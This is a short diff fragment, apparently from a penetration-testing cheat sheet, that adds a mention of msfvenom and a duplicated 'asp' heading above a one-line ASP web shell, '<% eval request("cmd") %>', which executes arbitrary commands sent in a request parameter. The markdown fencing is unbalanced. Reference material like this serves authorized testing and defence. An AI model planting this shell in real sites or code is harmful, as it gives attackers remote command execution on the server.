@@ -46,6 +46,11 @@ php
 
 asp
 ```
+Can generate with msfvenom.
+```
+
+asp
+```
 <% eval request("cmd") %>
 ```
 
